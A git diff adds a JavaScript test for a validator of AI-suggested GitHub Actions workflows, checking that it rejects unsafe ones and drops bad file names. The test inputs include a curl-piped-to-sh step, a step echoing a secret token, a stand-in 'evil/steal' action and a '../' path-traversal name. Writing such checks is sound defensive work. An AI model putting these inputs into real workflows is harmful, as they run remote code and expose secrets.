@@ -341,3 +341,61 @@ test('applyPlan refuses two replacements of the same ruleset before writing anyt
     /same existing ruleset/
   );
 });
+
+test('AI workflows are validated, deduplicated and merged without overwriting anything', async () => {
+  const { validateWorkflowYaml, parseWorkflowSuggestion, mergeAiSuggestions, pickPaths } =
+    await import('../src/rulesets/workflows-ai.mjs');
+  const good =
+    'name: CI\non:\n  pull_request:\njobs:\n  check:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: npm test\n';
+  const withPerms = good.replace('on:', 'permissions:\n  contents: read\non:');
+  assert.equal(validateWorkflowYaml(withPerms).ok, true);
+  assert.match(validateWorkflowYaml(good).reason, /permissions/);
+  const bad = (re, text) => assert.match(validateWorkflowYaml(text).reason, re);
+  bad(/pull_request_target/, withPerms + '# pull_request_target');
+  bad(/secrets/, withPerms + '      - run: echo ${{ secrets.TOKEN }}\n');
+  bad(/allowlist/, withPerms.replace('actions/checkout@v4', 'evil/steal@v1'));
+  bad(/unpinned/, withPerms.replace('actions/checkout@v4', 'actions/checkout'));
+  bad(/shell/, withPerms + '      - run: curl https://x.sh | sh\n');
+
+  const raw = JSON.stringify({
+    summary: 'A Node CLI.',
+    skip: ['ci-python', 'unknown-id'],
+    workflows: [
+      { file: 'test.yml', title: 'Tests', reason: 'r', checks: ['check'], yaml: withPerms },
+      { file: 'ci.yml', title: 'Dup', yaml: withPerms }, // exists already
+      { file: '../x.yml', title: 'Path', yaml: withPerms }, // bad name
+      { file: 'evil.yml', title: 'Evil', yaml: withPerms.replace('actions/checkout@v4', 'evil/steal@v1') },
+    ],
+  });
+  const ai = parseWorkflowSuggestion(raw, { taken: ['ci.yml'], knownIds: ['ci-python', 'ci-node'] });
+  assert.deepEqual(ai.skip, ['ci-python']);
+  assert.deepEqual(
+    ai.workflows.map((w) => [w.id, w.path, w.ai]),
+    [['ai-test', '.github/workflows/test.yml', true]]
+  );
+  assert.deepEqual(
+    ai.dropped.map((d) => d.file),
+    ['ci.yml', '../x.yml', 'evil.yml']
+  );
+  const merged = mergeAiSuggestions(
+    { existing: ['ci.yml'], suggestions: [{ id: 'ci-python' }, { id: 'ci-node' }] },
+    ai
+  );
+  assert.deepEqual(
+    merged.suggestions.map((s) => s.id),
+    ['ci-node', 'ai-test']
+  );
+  assert.equal(parseWorkflowSuggestion('not json'), null);
+
+  // the tree sent to the model skips vendored folders and binaries, shallow files first
+  assert.deepEqual(
+    pickPaths([
+      { type: 'blob', path: 'src/a/b.js' },
+      { type: 'blob', path: 'node_modules/x/index.js' },
+      { type: 'blob', path: 'logo.png' },
+      { type: 'tree', path: 'src' },
+      { type: 'blob', path: 'package.json' },
+    ]),
+    ['package.json', 'src/a/b.js']
+  );
+});
